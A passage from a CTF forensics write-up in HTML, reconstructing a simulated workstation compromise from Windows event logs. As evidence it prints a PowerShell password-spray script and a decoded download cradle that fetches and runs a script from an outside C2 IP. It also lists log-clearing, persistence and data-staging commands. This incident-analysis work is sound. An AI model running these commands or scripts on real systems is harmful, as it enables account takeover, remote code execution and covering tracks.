@@ -1,0 +1,982 @@
+<!doctype html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>The Case — Forensics writeup | c0ff33</title>
+  <meta name="description" content="A compromised workstation, a hijacked Edge update task, a password spray and a C2 beacon. Fifteen forensic questions, one case server, one flag.">
+  <meta name="author" content="c0ff33">
+  <meta name="theme-color" content="#07100c">
+  <meta property="og:title" content="The Case — Forensics writeup | c0ff33">
+  <meta property="og:description" content="A compromised workstation, a hijacked Edge update task, a password spray and a C2 beacon. Fifteen forensic questions, one case server, one flag.">
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="c0ff33 — CTF Writeups">
+  <meta property="og:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="The Case — Forensics writeup | c0ff33">
+  <meta name="twitter:description" content="A compromised workstation, a hijacked Edge update task, a password spray and a C2 beacon. Fifteen forensic questions, one case server, one flag.">
+  <meta name="twitter:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <link rel="icon" type="image/svg+xml" href="../assets/img/favicon.svg">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&family=Space+Grotesk:wght@500;600;700&display=swap" rel="stylesheet">
+  <script>
+(function () {
+  try {
+    var stored = localStorage.getItem('c0ff33-theme');
+    var theme = stored || 'dark';
+    document.documentElement.setAttribute('data-theme', theme);
+    var meta = document.querySelector('meta[name="theme-color"]');
+    if (meta) meta.setAttribute('content', theme === 'light' ? '#f3f6f1' : '#07100c');
+  } catch (e) {}
+})();
+</script>
+  <link rel="stylesheet" href="../assets/css/style.css">
+  
+</head>
+<body id="top" class="article-page">
+<a class="skip-link" href="#main">Skip to content</a>
+
+<header class="site-header">
+  <div class="container header-inner">
+    <a class="brand" href="../index.html" aria-label="c0ff33 home">
+      <span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span><span class="brand-caret" aria-hidden="true">_</span>
+    </a>
+    <nav class="nav" id="site-nav" aria-label="Main navigation">
+      <a href="../index.html#writeups" class="active">Writeups</a>
+      <a href="../index.html#categories">Categories</a>
+      <a href="../index.html#about">About</a>
+    </nav>
+    <div class="header-actions">
+      <a class="header-cta" href="../index.html#writeups">Browse archive</a>
+      <button class="icon-btn theme-toggle" id="theme-toggle" type="button" aria-label="Switch theme">
+        <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg><svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/></svg>
+      </button>
+      <button class="icon-btn menu-toggle" id="menu-toggle" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="site-nav">
+        <svg class="icon-menu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg><svg class="icon-close" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 6 12 12M18 6 6 18"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-progress" id="reading-progress" aria-hidden="true"></div>
+<main id="main">
+  <header class="article-hero" style="--cat:#ffb86b">
+    <div class="article-hero-grid" aria-hidden="true"></div>
+    <div class="container">
+      <a class="back-link" href="../index.html#writeups">← All writeups</a>
+      <div class="article-kicker">
+        <a class="badge badge-cat" href="../categories/forensics.html" style="--cat:#ffb86b"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 8V5a1 1 0 0 1 1-1h3M16 4h3a1 1 0 0 1 1 1v3M20 16v3a1 1 0 0 1-1 1h-3M8 20H5a1 1 0 0 1-1-1v-3"/><circle cx="12" cy="12" r="3.2"/><path d="M12 5.5v1M12 17.5v1M5.5 12h1M17.5 12h1"/></svg><span>Forensics</span></a>
+        <span class="kicker-pill">436 pts</span>
+        <span class="badge badge-diff diff-medium">Medium</span>
+        <span class="kicker-pill">AlphaCTF 2026</span>
+      </div>
+      <h1>The Case</h1>
+      <p class="article-deck">A compromised workstation, a hijacked Edge update task, a password spray and a C2 beacon. Fifteen forensic questions, one case server, one flag.</p>
+      <div class="article-meta">
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>16 min read</span>
+        <span class="meta-item">challenge by <strong>graychi</strong></span>
+        <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
+      </div>
+    </div>
+  </header>
+
+  <div class="container article-layout">
+    
+<aside class="article-side" aria-label="Table of contents">
+  <div class="toc-card">
+    <div class="toc-head"><span class="toc-dot"></span> On this page</div>
+    <ul class="toc-list"><li><a href="#tldr">TL;DR</a></li><li><a href="#1-getting-the-logs-out-of-mega">1. Getting the logs out of Mega</a></li><li><a href="#2-first-look-a-security-log-with-only-173-events">2. First look: a Security log with only 173 events</a></li><li><a href="#3-the-timeline">3. The timeline</a></li><li><a href="#4-the-password-spray-33-failures-and-one-bawhoosh">4. The password spray: 33 failures and one bawhoosh</a></li><li><a href="#5-the-encoded-powershell-beacon">5. The encoded PowerShell beacon</a></li><li><a href="#6-discovery-and-the-rogue-account">6. Discovery and the rogue account</a></li><li><a href="#7-three-persistence-mechanisms">7. Three persistence mechanisms</a><ul class="toc-list"><li><a href="#71-scheduled-task">7.1 Scheduled task</a></li><li><a href="#72-fake-windows-defender-service">7.2 Fake Windows Defender service</a></li><li><a href="#73-run-key">7.3 Run key</a></li></ul></li><li><a href="#8-exfiltration-and-covering-the-tracks">8. Exfiltration and covering the tracks</a></li><li><a href="#9-the-clearing-that-did-not-clear-everything">9. The clearing that did not clear everything</a></li><li><a href="#10-the-piece-that-is-easy-to-miss-the-hijacked-edge-task">10. The piece that is easy to miss: the hijacked Edge task</a></li><li><a href="#11-the-case-server-and-the-token-detour">11. The case server, and the token detour</a></li><li><a href="#12-the-15-questions-and-answers">12. The 15 questions and answers</a></li><li><a href="#13-iocs">13. IOCs</a></li><li><a href="#14-mitre-attck-mapping">14. MITRE ATT&amp;CK mapping</a></li><li><a href="#15-what-i-took-away-from-this-one">15. What I took away from this one</a></li><li><a href="#appendix-reproducing-the-analysis">Appendix: reproducing the analysis</a></li></ul>
+    <a class="toc-top" href="#top">Back to top ↑</a>
+  </div>
+</aside>
+    <article class="prose" id="article">
+      
+<details class="toc-mobile">
+  <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
+  <ul class="toc-list"><li><a href="#tldr">TL;DR</a></li><li><a href="#1-getting-the-logs-out-of-mega">1. Getting the logs out of Mega</a></li><li><a href="#2-first-look-a-security-log-with-only-173-events">2. First look: a Security log with only 173 events</a></li><li><a href="#3-the-timeline">3. The timeline</a></li><li><a href="#4-the-password-spray-33-failures-and-one-bawhoosh">4. The password spray: 33 failures and one bawhoosh</a></li><li><a href="#5-the-encoded-powershell-beacon">5. The encoded PowerShell beacon</a></li><li><a href="#6-discovery-and-the-rogue-account">6. Discovery and the rogue account</a></li><li><a href="#7-three-persistence-mechanisms">7. Three persistence mechanisms</a><ul class="toc-list"><li><a href="#71-scheduled-task">7.1 Scheduled task</a></li><li><a href="#72-fake-windows-defender-service">7.2 Fake Windows Defender service</a></li><li><a href="#73-run-key">7.3 Run key</a></li></ul></li><li><a href="#8-exfiltration-and-covering-the-tracks">8. Exfiltration and covering the tracks</a></li><li><a href="#9-the-clearing-that-did-not-clear-everything">9. The clearing that did not clear everything</a></li><li><a href="#10-the-piece-that-is-easy-to-miss-the-hijacked-edge-task">10. The piece that is easy to miss: the hijacked Edge task</a></li><li><a href="#11-the-case-server-and-the-token-detour">11. The case server, and the token detour</a></li><li><a href="#12-the-15-questions-and-answers">12. The 15 questions and answers</a></li><li><a href="#13-iocs">13. IOCs</a></li><li><a href="#14-mitre-attck-mapping">14. MITRE ATT&amp;CK mapping</a></li><li><a href="#15-what-i-took-away-from-this-one">15. What I took away from this one</a></li><li><a href="#appendix-reproducing-the-analysis">Appendix: reproducing the analysis</a></li></ul>
+</details>
+      
+<div class="flag-panel is-solved">
+  <div class="flag-head"><span class="flag-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12 4 4L19 6"/></svg></span><span>FLAG</span><span class="flag-tag">captured</span></div>
+  <div class="flag-value">
+    <code>Alphactf{Gr8_J0b_YoU_S0lV3d_The_C4s3_&lt;:)}</code>
+    <button class="flag-copy" type="button" data-copy="Alphactf{Gr8_J0b_YoU_S0lV3d_The_C4s3_&lt;:)}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
+  </div>
+</div>
+      <blockquote>
+<p><strong>Spoiler warning.</strong> This writeup contains the full solution and the flag.
+If the CTF is still running, stop reading now and come back later.</p>
+</blockquote>
+<p><strong>Artifact:</strong> <code>artifacts.zip</code> from the challenge Mega link<br>
+<strong>Case server:</strong> <code>nc 5.182.33.151 7777</code>  </p>
+<hr>
+<h2 id="tldr">TL;DR</h2>
+<p>A workstation called <strong>DESKTOP‑9H6ND5Q</strong> was compromised. The attacker:</p>
+<ol>
+<li>Hijacked the built‑in scheduled task <code>\MicrosoftEdgeUpdateTaskMachineUA</code> to launch <code>cmd.exe</code> as <code>graychi</code>.</li>
+<li>Ran <code>C:\ProgramData\Updates\svccheck.ps1</code>, a local password spray against <code>graychi</code>.</li>
+<li>Found the password <strong><code>bawhoosh</code></strong> on the 34th (last) attempt, after 33 failures.</li>
+<li>Beaconed to <strong><code>185.220.101.47:8080</code></strong> and pulled <code>http://185.220.101.47:8080/gate.php/update.ps1</code>.</li>
+<li>Created the local admin <strong><code>svc_backup</code></strong> with password <strong><code>NoGameNoLife123##</code></strong>.</li>
+<li>Added three persistence mechanisms: task <code>SystemUpdateTask</code>, service <code>WinDefendUpd</code>, and Run‑key value <code>OneDriveSync</code>.</li>
+<li>Staged <code>C:\ProgramData\Updates\backup.tar</code> for exfiltration.</li>
+<li>Cleared several event logs and rebooted the machine.</li>
+</ol>
+<p>The case server asked 15 questions. All 15 answers and the final flag are below.</p>
+<hr>
+<h2 id="1-getting-the-logs-out-of-mega">1. Getting the logs out of Mega</h2>
+<p>The challenge linked a Mega file, and <code>megatools</code> was not installed. Mega links are
+client‑side encrypted, so a plain <code>wget</code> only downloads ciphertext. I used Mega&rsquo;s
+HTTP API directly and did the decryption in Python.</p>
+<p>The important parts of a Mega file link are:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>https://mega.nz/file/&lt;file-id&gt;#&lt;key&gt;</code></pre></div>
+<p>The key is base64url. For a file link it decodes to 32 bytes, which Mega treats as
+eight big‑endian 32‑bit words. The AES key is the XOR of the first four words with
+the last four, and the CTR counter is built from words 4 and 5:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">file_key</span> <span class="o">=</span> <span class="n">base64url_to_a32</span><span class="p">(</span><span class="n">key</span><span class="p">)</span>
+<span class="n">k</span>  <span class="o">=</span> <span class="p">(</span><span class="n">file_key</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">^</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">4</span><span class="p">],</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">^</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">5</span><span class="p">],</span>
+      <span class="n">file_key</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span> <span class="o">^</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">6</span><span class="p">],</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span> <span class="o">^</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">7</span><span class="p">])</span>
+<span class="n">iv</span> <span class="o">=</span> <span class="n">file_key</span><span class="p">[</span><span class="mi">4</span><span class="p">:</span><span class="mi">6</span><span class="p">]</span> <span class="o">+</span> <span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>          <span class="c1"># high 64 bits of the CTR counter</span></code></pre></div>
+<p>The file metadata (<code>at</code>) is AES‑CBC encrypted with the same XOR key; the file
+contents are AES‑128‑CTR encrypted with <code>k</code> and the counter above. Once the API
+returned the download URL, I decrypted the stream on the fly and wrote the zip.</p>
+<p>Result:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>artifacts.zip   987,117 bytes
+sha256          0822d53ecb4ee82e6da8207bf9f91fe60e06c1bfa107b2bff6a9a2ced1c8c8b5
+365 .evtx files 49,795,072 bytes uncompressed</code></pre></div>
+<p>Most of the 365 files were empty channel stubs. The ones that mattered were
+<code>Security.evtx</code>, <code>System.evtx</code>, <code>Microsoft-Windows-PowerShell%4Operational.evtx</code>,
+<code>Windows PowerShell.evtx</code>, and
+<code>Microsoft-Windows-TaskScheduler%4Operational.evtx</code>.</p>
+<p>One timestamp note: the EVTX <code>SystemTime</code> values are UTC. The zip entries are
+stamped <code>09:18</code>, which suggests the workstation was on UTC+1, so the incident was
+at <strong>09:18 local / 08:18 UTC</strong> on 2026‑12‑10. I use UTC below.</p>
+<hr>
+<h2 id="2-first-look-a-security-log-with-only-173-events">2. First look: a Security log with only 173 events</h2>
+<p>I parsed every record into JSON lines with <code>python-evtx</code> (file, timestamp, event
+ID, provider, channel, record ID, <code>EventData</code>, <code>UserData</code>). That produced about
+<strong>14,665 events</strong>, which is small enough to work with but noisy enough that a
+timeline alone is not enough.</p>
+<p>The first surprise was <code>Security.evtx</code>: it contained only <strong>173 events</strong>, all
+between <code>2026-12-10 08:18:05</code> and <code>08:18:26</code> UTC. A normal workstation Security
+log does not look like that. The oldest event was <strong>1102</strong>, “The audit log was
+cleared”, and the subject was <code>graychi</code>.</p>
+<p>That set the scene: the attacker had already cleared the log and we were looking
+at the small window that survived.</p>
+<p>Useful counts in that window:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Event ID</th>
+<th>Meaning</th>
+<th style="text-align: right;">Count</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>4625</td>
+<td>failed logon</td>
+<td style="text-align: right;">33</td>
+</tr>
+<tr>
+<td>4776</td>
+<td>credential validation</td>
+<td style="text-align: right;">34</td>
+</tr>
+<tr>
+<td>4688</td>
+<td>process creation</td>
+<td style="text-align: right;">30</td>
+</tr>
+<tr>
+<td>4689</td>
+<td>process exit</td>
+<td style="text-align: right;">40</td>
+</tr>
+<tr>
+<td>4624</td>
+<td>successful logon</td>
+<td style="text-align: right;">4</td>
+</tr>
+<tr>
+<td>4720</td>
+<td>user account created</td>
+<td style="text-align: right;">1</td>
+</tr>
+<tr>
+<td>4698</td>
+<td>scheduled task created</td>
+<td style="text-align: right;">1</td>
+</tr>
+<tr>
+<td>4697</td>
+<td>service installed</td>
+<td style="text-align: right;">1</td>
+</tr>
+<tr>
+<td>4657</td>
+<td>registry value modified</td>
+<td style="text-align: right;">1</td>
+</tr>
+<tr>
+<td>1102</td>
+<td>Security log cleared</td>
+<td style="text-align: right;">1</td>
+</tr>
+</tbody>
+</table></div>
+<p>The rest of the story lived in System, PowerShell Operational, the classic
+Windows PowerShell log, and Task Scheduler.</p>
+<hr>
+<h2 id="3-the-timeline">3. The timeline</h2>
+<p>The EVTX timestamps below are UTC. Local time was UTC+1, so add one hour if you
+are reading the workstation’s wall clock.</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Time (UTC)</th>
+<th>What happened</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>08:18:05.148</td>
+<td><code>wevtutil cl "Microsoft-Windows-TaskScheduler/Operational"</code></td>
+</tr>
+<tr>
+<td>08:18:05.161</td>
+<td><code>wevtutil cl "System"</code></td>
+</tr>
+<tr>
+<td>08:18:05.172</td>
+<td><code>wevtutil cl "Security"</code></td>
+</tr>
+<tr>
+<td>08:18:05.175</td>
+<td>Security <strong>1102</strong> — log cleared by <code>graychi</code></td>
+</tr>
+<tr>
+<td>08:18:05.185</td>
+<td><code>powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\ProgramData\Updates\svccheck.ps1</code></td>
+</tr>
+<tr>
+<td>08:18:06.283</td>
+<td>PowerShell <strong>4104</strong> — full <code>svccheck.ps1</code> script block logged</td>
+</tr>
+<tr>
+<td>08:18:06.634</td>
+<td><code>csc.exe</code> compiles the <code>LogonUser</code> P/Invoke wrapper for <code>Add-Type</code></td>
+</tr>
+<tr>
+<td>08:18:06.869</td>
+<td>First <strong>4625</strong> failed logon</td>
+</tr>
+<tr>
+<td>08:18:13.566</td>
+<td><strong>4776</strong> success (<code>0x0</code>) for <code>graychi</code></td>
+</tr>
+<tr>
+<td>08:18:13.567</td>
+<td><strong>4624</strong> logon type <strong>3</strong>, process <code>powershell.exe</code>, logon ID <code>0x4b4db</code></td>
+</tr>
+<tr>
+<td>08:18:13.618</td>
+<td>Encoded PowerShell beacon starts</td>
+</tr>
+<tr>
+<td>08:18:14.347</td>
+<td><strong>4104</strong> — decoded C2 cradle: <code>http://185.220.101.47:8080/gate.php/update.ps1</code></td>
+</tr>
+<tr>
+<td>08:18:14.758</td>
+<td><code>whoami /all</code></td>
+</tr>
+<tr>
+<td>08:18:14.817</td>
+<td><code>net user</code></td>
+</tr>
+<tr>
+<td>08:18:14.836</td>
+<td><code>net localgroup administrators</code></td>
+</tr>
+<tr>
+<td>08:18:14.852</td>
+<td><code>systeminfo</code></td>
+</tr>
+<tr>
+<td>08:18:19.433</td>
+<td><code>ipconfig /all</code></td>
+</tr>
+<tr>
+<td>08:18:19.447</td>
+<td><code>tasklist</code></td>
+</tr>
+<tr>
+<td>08:18:19.598</td>
+<td>PowerShell <code>New-LocalUser</code> + <code>Add-LocalGroupMember</code></td>
+</tr>
+<tr>
+<td>08:18:20.342</td>
+<td><strong>4104</strong> — <code>svc_backup</code> creation command</td>
+</tr>
+<tr>
+<td>08:18:21.340</td>
+<td><strong>4720</strong> — <code>svc_backup</code> created</td>
+</tr>
+<tr>
+<td>08:18:21.373</td>
+<td><strong>4732</strong> — <code>svc_backup</code> added to <code>Administrators</code></td>
+</tr>
+<tr>
+<td>08:18:21.397</td>
+<td><code>schtasks /Create /TN "SystemUpdateTask" ...</code></td>
+</tr>
+<tr>
+<td>08:18:21.415</td>
+<td>Task Scheduler <strong>106/140</strong> — <code>\SystemUpdateTask</code> registered</td>
+</tr>
+<tr>
+<td>08:18:21.421</td>
+<td><code>sc create WinDefendUpd binPath= "C:\ProgramData\Updates\svc.exe -k netsvc" ...</code></td>
+</tr>
+<tr>
+<td>08:18:21.424</td>
+<td>System <strong>7045</strong> — service <code>Windows Defender Update</code> installed</td>
+</tr>
+<tr>
+<td>08:18:21.426</td>
+<td>Security <strong>4697</strong> — service <code>WinDefendUpd</code> installed</td>
+</tr>
+<tr>
+<td>08:18:21.430</td>
+<td><code>reg add "HKCU\...\Run" /v OneDriveSync ...</code></td>
+</tr>
+<tr>
+<td>08:18:21.435</td>
+<td>Security <strong>4657</strong> — <code>OneDriveSync</code> Run value set</td>
+</tr>
+<tr>
+<td>08:18:21.442</td>
+<td><code>tar.exe -cf C:\ProgramData\Updates\backup.tar -C C:\ProgramData\Updates\exfil .</code></td>
+</tr>
+<tr>
+<td>08:18:21.455</td>
+<td><code>wevtutil cl "Application"</code></td>
+</tr>
+<tr>
+<td>08:18:21.463</td>
+<td><code>wevtutil cl "Windows PowerShell"</code></td>
+</tr>
+<tr>
+<td>08:18:21.478</td>
+<td><code>shutdown /s /t 5 /f</code></td>
+</tr>
+<tr>
+<td>08:18:21.487</td>
+<td>System <strong>1074</strong> — shutdown initiated by <code>graychi</code></td>
+</tr>
+<tr>
+<td>08:18:21.493</td>
+<td>Task Scheduler <strong>201/102</strong> — <code>\MicrosoftEdgeUpdateTaskMachineUA</code> action <code>cmd.exe</code> completed as <code>graychi</code></td>
+</tr>
+<tr>
+<td>08:18:26.659</td>
+<td>Security <strong>1100</strong> — event log service stopped</td>
+</tr>
+</tbody>
+</table></div>
+<p>The whole hands‑on‑keyboard portion lasted about <strong>16 seconds</strong>. That is a nice
+reminder of how fast a scripted intrusion can move.</p>
+<hr>
+<h2 id="4-the-password-spray-33-failures-and-one-bawhoosh">4. The password spray: 33 failures and one <code>bawhoosh</code></h2>
+<p>PowerShell Operational was <strong>not</strong> cleared, and Event ID <strong>4104</strong> gave up the full
+script:</p>
+<div class="code-block" data-lang="powershell"><div class="code-head"><span class="code-lang">powershell</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">$ErrorActionPreference</span><span class="p">=</span><span class="s1">&#39;SilentlyContinue&#39;</span>
+<span class="nb">Add-Type</span> <span class="n">-TypeDefinition</span> <span class="s1">&#39;using System;using System.Runtime.InteropServices;public class Native{[DllImport(&quot;advapi32.dll&quot;,SetLastError=true)]public static extern bool LogonUser(string user,string domain,string pass,int type,int prov,out IntPtr token);}&#39;</span>
+<span class="nv">$target</span><span class="p">=</span><span class="s1">&#39;graychi&#39;</span>
+<span class="nv">$hostname</span><span class="p">=</span><span class="nv">$env:COMPUTERNAME</span>
+<span class="nv">$wordlist</span><span class="p">=@(</span><span class="s1">&#39;Summer2023&#39;</span><span class="p">,</span><span class="s1">&#39;Password1&#39;</span><span class="p">,</span><span class="s1">&#39;Welcome1&#39;</span><span class="p">,</span><span class="s1">&#39;P@ssw0rd&#39;</span><span class="p">,</span><span class="s1">&#39;graychi123&#39;</span><span class="p">,</span><span class="s1">&#39;Autumn2024&#39;</span><span class="p">,</span><span class="s1">&#39;Qwerty123&#39;</span><span class="p">,</span><span class="s1">&#39;admin&#39;</span><span class="p">,</span><span class="s1">&#39;letmein&#39;</span><span class="p">,</span><span class="s1">&#39;Passw0rd!&#39;</span><span class="p">,</span><span class="s1">&#39;Spring2024&#39;</span><span class="p">,</span><span class="s1">&#39;Winter2024&#39;</span><span class="p">,</span><span class="s1">&#39;Company123&#39;</span><span class="p">,</span><span class="s1">&#39;Changeme1&#39;</span><span class="p">,</span><span class="s1">&#39;Dragon2024&#39;</span><span class="p">,</span><span class="s1">&#39;Hunter2024&#39;</span><span class="p">,</span><span class="s1">&#39;Baseball1&#39;</span><span class="p">,</span><span class="s1">&#39;Monkey123&#39;</span><span class="p">,</span><span class="s1">&#39;Football1&#39;</span><span class="p">,</span><span class="s1">&#39;Shadow2024&#39;</span><span class="p">,</span><span class="s1">&#39;Master123&#39;</span><span class="p">,</span><span class="s1">&#39;Trustno1&#39;</span><span class="p">,</span><span class="s1">&#39;Sunshine1&#39;</span><span class="p">,</span><span class="s1">&#39;Welcome123&#39;</span><span class="p">,</span><span class="s1">&#39;Summer2024&#39;</span><span class="p">,</span><span class="s1">&#39;Liverpool1&#39;</span><span class="p">,</span><span class="s1">&#39;Superman1&#39;</span><span class="p">,</span><span class="s1">&#39;Iloveyou1&#39;</span><span class="p">,</span><span class="s1">&#39;Ranger2024&#39;</span><span class="p">,</span><span class="s1">&#39;Cheese123&#39;</span><span class="p">,</span><span class="s1">&#39;Pokemon99&#39;</span><span class="p">,</span><span class="s1">&#39;Jordan23&#39;</span><span class="p">,</span><span class="s1">&#39;Access123&#39;</span><span class="p">,</span><span class="s1">&#39;bawhoosh&#39;</span><span class="p">)</span>
+<span class="k">foreach</span><span class="p">(</span><span class="nv">$guess</span> <span class="k">in</span> <span class="nv">$wordlist</span><span class="p">){</span>
+  <span class="nv">$tok</span><span class="p">=</span><span class="no">[IntPtr]</span><span class="p">::</span><span class="n">Zero</span>
+  <span class="k">if</span><span class="p">(</span><span class="no">[Native]</span><span class="p">::</span><span class="n">LogonUser</span><span class="p">(</span><span class="nv">$target</span><span class="p">,</span><span class="nv">$hostname</span><span class="p">,</span><span class="nv">$guess</span><span class="p">,</span><span class="n">3</span><span class="p">,</span><span class="n">0</span><span class="p">,</span><span class="no">[ref]</span><span class="nv">$tok</span><span class="p">)){</span> <span class="nv">$found</span><span class="p">=</span><span class="nv">$guess</span><span class="p">;</span> <span class="k">break</span> <span class="p">}</span>
+  <span class="nb">Start-Sleep</span> <span class="n">-Milliseconds</span> <span class="n">200</span>
+<span class="p">}</span></code></pre></div>
+<p>It is a local password spray against <code>graychi</code>. <code>LogonUser</code> uses logon type <code>3</code>
+(network logon), the script sleeps 200 ms after each failure, and it stops on the
+first success.</p>
+<p>The Security log matches the script exactly:</p>
+<ul>
+<li><strong>34</strong> <code>4776</code> credential‑validation events.</li>
+<li><strong>33</strong> <code>4625</code> failures, all <code>0xC000006A</code> (bad password).</li>
+<li>One <code>4776</code> with status <code>0x0</code>.</li>
+<li>One <code>4624</code> type 3 immediately after.</li>
+</ul>
+<p>The wordlist has 34 entries. Only the first 33 failed, so the successful guess was
+the 34th and last word:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>bawhoosh</code></pre></div>
+<p>The timing confirms it too: the last failure is at <code>08:18:13.363</code>, the loop sleeps
+200 ms, and the successful logon lands at <code>08:18:13.567</code>.</p>
+<p>That answers questions 1–4.</p>
+<hr>
+<h2 id="5-the-encoded-powershell-beacon">5. The encoded PowerShell beacon</h2>
+<p>Right after the successful logon, a second PowerShell process appeared:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand JABjADIAPQAnAGgAdAB0AHAA...</code></pre></div>
+<p>Decoding the base64 gives the download cradle:</p>
+<div class="code-block" data-lang="powershell"><div class="code-head"><span class="code-lang">powershell</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nv">$c2</span><span class="p">=</span><span class="s1">&#39;http://185.220.101.47:8080/gate.php/update.ps1&#39;</span><span class="p">;</span>
+<span class="k">try</span><span class="p">{</span>
+  <span class="nv">$r</span><span class="p">=</span><span class="no">[Net.HttpWebRequest]</span><span class="p">::</span><span class="n">Create</span><span class="p">(</span><span class="nv">$c2</span><span class="p">);</span>
+  <span class="nv">$r</span><span class="p">.</span><span class="n">Timeout</span><span class="p">=</span><span class="n">3000</span><span class="p">;</span>
+  <span class="nv">$r</span><span class="p">.</span><span class="n">UserAgent</span><span class="p">=</span><span class="s1">&#39;Mozilla/5.0 (Windows NT 10.0; Win64; x64)&#39;</span><span class="p">;</span>
+  <span class="nv">$d</span><span class="p">=(</span><span class="nb">New-Object</span> <span class="n">IO</span><span class="p">.</span><span class="n">StreamReader</span><span class="p">(</span><span class="nv">$r</span><span class="p">.</span><span class="n">GetResponse</span><span class="p">().</span><span class="n">GetResponseStream</span><span class="p">())).</span><span class="n">ReadToEnd</span><span class="p">();</span>
+  <span class="nb">Invoke-Expression</span> <span class="nv">$d</span>
+<span class="p">}</span><span class="k">catch</span><span class="p">{}</span></code></pre></div>
+<p>So:</p>
+<ul>
+<li><strong>C2:</strong> <code>185.220.101.47:8080</code></li>
+<li><strong>URL:</strong> <code>http://185.220.101.47:8080/gate.php/update.ps1</code></li>
+<li><strong>User‑Agent:</strong> <code>Mozilla/5.0 (Windows NT 10.0; Win64; x64)</code></li>
+</ul>
+<p>PowerShell 4104 logged the decoded block a fraction of a second later, which is
+why the payload was recoverable even though the classic PowerShell log was later
+cleared. That answers questions 5–7.</p>
+<hr>
+<h2 id="6-discovery-and-the-rogue-account">6. Discovery and the rogue account</h2>
+<p>After the beacon, the operator ran a short discovery burst:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>whoami /all
+net user
+net localgroup administrators
+systeminfo
+ipconfig /all
+tasklist</code></pre></div>
+<p>Then PowerShell created a new local account and added it to the local
+Administrators group:</p>
